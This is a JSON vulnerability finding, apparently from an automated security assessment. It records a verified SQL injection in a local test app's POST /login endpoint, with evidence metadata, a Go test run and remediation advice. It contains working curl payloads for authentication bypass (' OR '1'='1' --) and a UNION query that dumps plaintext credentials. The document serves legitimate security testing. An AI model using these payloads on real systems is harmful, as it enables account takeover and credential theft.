@@ -1,0 +1,120 @@
+{
+	"id": "fnd_b72f64c8",
+	"title": "SQL injection in POST /login (username and password) enables authentication bypass and plaintext credential disclosure",
+	"severity": "high",
+	"cvss": 9.1,
+	"cwe": "CWE-89",
+	"owasp": "A03:2021",
+	"vuln_class": "sqli",
+	"asset_ids": [
+		"ast_c93d7c04",
+		"ast_00117abf"
+	],
+	"endpoint": "http://127.0.0.1:18080/login",
+	"parameter": "username, password",
+	"status": "verified",
+	"confidence": "observed",
+	"proof_basis": "executed_live",
+	"preconditions": "None. Unauthenticated network access to POST /login over HTTP. No cookies, session or credentials required.",
+	"evidence": [
+		{
+			"id": "ev_3c4cbb60",
+			"kind": "http_response",
+			"title": "Baseline: wrong password for existing user is rejected (Invalid credentials)",
+			"source": "webscanner",
+			"command": "curl -sS -i -X POST --data-urlencode 'username=admin' --data-urlencode 'password=wrongpassword' http://127.0.0.1:18080/login",
+			"artifact": "./.exocomp/evidence/fnd_b72f64c8/ev_3c4cbb60-ev-login-baseline.txt",
+			"sha256": "0bb5b23243c701a268a864d2a3de4b276126180b8981d42bd6a62629549b3d0f",
+			"size": 561,
+			"content_type": "text/plain",
+			"created_at": "2026-12-14 20:10:34"
+		},
+		{
+			"id": "ev_d423f022",
+			"kind": "http_response",
+			"title": "Authentication bypass: username=' OR '1'='1' -- returns Welcome, admin (admin)",
+			"source": "webscanner",
+			"command": "curl -sS -i -X POST --data-urlencode \"username=' OR '1'='1' --\" --data-urlencode 'password=x' http://127.0.0.1:18080/login",
+			"artifact": "./.exocomp/evidence/fnd_b72f64c8/ev_d423f022-ev-login-sqli-bypass.txt",
+			"sha256": "5823653a09e777020cf6004d6abde96ef953319cbc8f1701fb9d70123eacf81f",
+			"size": 564,
+			"content_type": "text/plain",
+			"created_at": "2026-12-14 20:10:34"
+		},
+		{
+			"id": "ev_7d4c2b5a",
+			"kind": "http_response",
+			"title": "UNION extraction through the same injection dumps all plaintext credentials",
+			"source": "webscanner",
+			"command": "curl -sS -i -X POST --data-urlencode \"username=' OR 1=0 UNION SELECT 1,(SELECT group_concat(username||':'||password||':'||role) FROM users),'x' --\" --data-urlencode 'password=x' http://127.0.0.1:18080/login",
+			"artifact": "./.exocomp/evidence/fnd_b72f64c8/ev_7d4c2b5a-ev-login-sqli-credential-dump.txt",
+			"sha256": "3455990e18e56497891839cdee392f07af7256be7894e9937a2ef089cc81bb49",
+			"size": 594,
+			"content_type": "text/plain",
+			"created_at": "2026-12-14 20:10:35"
+		},
+		{
+			"id": "ev_1dae19a9",
+			"kind": "note",
+			"title": "White-box confirmation: handle_login() interpolates both parameters unescaped",
+			"source": "webscanner",
+			"artifact": "./.exocomp/evidence/fnd_b72f64c8/ev_1dae19a9-ev-source-excerpts.md",
+			"sha256": "59c8e6827aa43586548ebb77fe0d71c7c0b5e0450adea140937c11e0a58acaad",
+			"size": 4497,
+			"content_type": "text/markdown",
+			"created_at": "2026-12-14 20:10:35"
+		},
+		{
+			"id": "ev_021de340",
+			"kind": "unit_test",
+			"title": "Go reproduction test: TestLoginSQLInjection (fnd_b72f64c8)",
+			"source": "reproducer (Mira Proofeix, round 2)",
+			"artifact": "./.exocomp/evidence/fnd_b72f64c8/ev_021de340-login_sqli_test.go",
+			"sha256": "020f058422ea908bb5a3e59accc78d243470978c1c0b9cbf19089f2f4b007379",
+			"size": 4501,
+			"content_type": "text/x-go",
+			"created_at": "2026-12-14 20:15:10"
+		},
+		{
+			"id": "ev_8fd4f993",
+			"kind": "http_response",
+			"title": "Round-2 captured live responses: baseline, username bypass, password bypass, error-based, users-table UNION extraction",
+			"source": "Go test harness (exocomp-repro-2/findings/fnd_b72f64c8)",
+			"artifact": "./.exocomp/evidence/fnd_b72f64c8/ev_8fd4f993-fnd_b72f64c8_login_sqli_responses.txt",
+			"sha256": "a1c76e598d4d7b4996a47255b48aae7218773e5500559939ee722034ad3a41de",
+			"size": 3082,
+			"content_type": "text/plain",
+			"created_at": "2026-12-14 20:15:10"
+		},
+		{
+			"id": "ev_8559083c",
+			"kind": "test_run",
+			"title": "Test run: fnd_b72f64c8 login SQLi reproduction (exit 0)",
+			"source": "reproducer (Mira Proofeix, round 2)",
+			"command": "go -C ./work/repro-2 test -v -count=1 ./findings/fnd_b72f64c8/",
+			"exit_code": 0,
+			"environment": {
+				"GO_BIN": "go1.27.4-X:nodwarf5 linux/amd64",
+				"REPRO_EVIDENCE_DIR": "\u003cmodule\u003e/evidence (default, not set explicitly)",
+				"REPRO_TARGET_URL": "http://127.0.0.1:18080",
+				"container": "none (containers.Images: 0 images available); tests executed directly on the sandbox host against http://127.0.0.1:18080",
+				"network": "loopback only to the single in-scope asset; no outbound network used"
+			},
+			"content": "$ go -C ./work/repro-2 test -v -count=1 ./findings/fnd_b72f64c8/\n=== RUN   TestLoginSQLInjection\n=== RUN   TestLoginSQLInjection/1_baseline_wrong_password\n=== RUN   TestLoginSQLInjection/2_auth_bypass_username\n=== RUN   TestLoginSQLInjection/3_auth_bypass_password\n=== RUN   TestLoginSQLInjection/4_error_based_disclosure\n=== RUN   TestLoginSQLInjection/5_union_extract_users_table\n--- PASS: TestLoginSQLInjection (0.01s)\n    --- PASS: TestLoginSQLInjection/1_baseline_wrong_password (0.00s)\n    --- PASS: TestLoginSQLInjection/2_auth_bypass_username (0.00s)\n    --- PASS: TestLoginSQLInjection/3_auth_bypass_password (0.00s)\n    --- PASS: TestLoginSQLInjection/4_error_based_disclosure (0.00s)\n    --- PASS: TestLoginSQLInjection/5_union_extract_users_table (0.00s)\nPASS\nok  \texocomp-repro-2/findings/fnd_b72f64c8\t0.008s\nexit code: 0\n\nAssertions verified against live responses (see fnd_b72f64c8_login_sqli_responses.txt):\n  1) admin/wrongpassword   -\u003e 200 \"Invalid credentials.\"\n  2) \"' OR '1'='1' --\"/x  -\u003e 200 \"Welcome, admin (admin).\"\n  3) alice/\"' OR '1'='1\"  -\u003e 200 \"Welcome, admin (admin).\"\n  4) \"admin'\"/x           -\u003e 500 \"SQL error: unrecognized token: \\\"x'\\\"\"\n  5) UNION SELECT users    -\u003e 200 \"Welcome, admin:admin:admin,alice:wonderland:user (x).\"",
+			"artifact": "./.exocomp/evidence/fnd_b72f64c8/ev_8559083c-evidence.txt",
+			"sha256": "d38b65bc157332f786214d199a7ec480938b57d33f3611419305ec9333e47bae",
+			"size": 1261,
+			"content_type": "text/plain",
+			"created_at": "2026-12-14 20:15:10"
+		}
+	],
+	"reproduction": "1) Baseline (verifies the oracle discriminates):\n   curl -sS -i -X POST --data-urlencode 'username=admin' --data-urlencode 'password=wrongpassword' http://127.0.0.1:18080/login\n   -\u003e HTTP/1.0 200 OK, body contains \"\u003cp\u003eInvalid credentials.\u003c/p\u003e\"\n\n2) Authentication bypass (username parameter):\n   curl -sS -i -X POST --data-urlencode \"username=' OR '1'='1' --\" --data-urlencode 'password=x' http://127.0.0.1:18080/login\n   -\u003e HTTP/1.0 200 OK, body contains \"\u003cp\u003eWelcome, admin (admin).\u003c/p\u003e\"\n   Any password value works.\n\n3) Authentication bypass (password parameter, independent injection point):\n   curl -sS -i -X POST --data-urlencode 'username=alice' --data-urlencode \"password=' OR '1'='1\" http://127.0.0.1:18080/login\n   -\u003e HTTP/1.0 200 OK, body contains \"\u003cp\u003eWelcome, admin (admin).\u003c/p\u003e\"\n\n4) Error-based confirmation:\n   curl -sS -i -X POST --data-urlencode \"username=admin'\" --data-urlencode 'password=x' http://127.0.0.1:18080/login\n   -\u003e HTTP/1.0 500 Internal Server Error, body \"SQL error: unrecognized token: \\\"x'\\\"\"\n\n5) Data extraction (full plaintext credential dump) - uses the same UNION technique as the /search finding:\n   curl -sS -i -X POST --data-urlencode \"username=' OR 1=0 UNION SELECT 1,(SELECT group_concat(username||':'||password||':'||role) FROM users),'x' --\" --data-urlencode 'password=x' http://127.0.0.1:18080/login\n   -\u003e HTTP/1.0 200 OK, body contains \"\u003cp\u003eWelcome, admin:admin:admin,alice:wonderland:user (x).\u003c/p\u003e\"",
+	"impact": "Complete bypass of the authentication check: any password is accepted for the first user row in the table, returning \"Welcome, admin (admin)\" and disclosing the username and role. Because the query result is echoed back, the same injection is a two-parameter UNION/SELECT oracle that dumps every account and its plaintext password from the users table (\"admin:admin:admin,alice:wonderland:user\") without any credential guessing. An unauthenticated attacker therefore obtains full plaintext credentials for all accounts, which are additionally reusable against any other system where the same secrets are used. Attacker cost is one unauthenticated HTTP request.",
+	"remediation": "Use a parameterised/prepared statement instead of f-string interpolation, e.g. connection.execute(\"SELECT id, username, role FROM users WHERE username = ? AND password = ?\", (username, password)). Store passwords with a memory-hard KDF (argon2id/bcrypt/scrypt) instead of plaintext comparison; return a single generic \"Invalid credentials\" message with no SQL error text; never echo query results (username/role) that are derived from injectable input; and serve the login form over TLS.",
+	"counterevidence": "Mitigating factors recorded as facts: (a) the application issues no session cookie or token and performs no authorization checks on any route, so a successful bypass grants no access to protected functionality - the demonstrable impact is credential/oracle disclosure; (b) the endpoint is served over cleartext HTTP only (already recorded as fnd_35d21755).",
+	"source_scan_id": "disc2-web-auth",
+	"created_at": "2026-12-14 20:10:31",
+	"updated_at": "2026-12-14 20:15:11",
+	"verified_at": "2026-12-14 20:15:11",
+	"verified_by": "Mira Proofeix"
+}
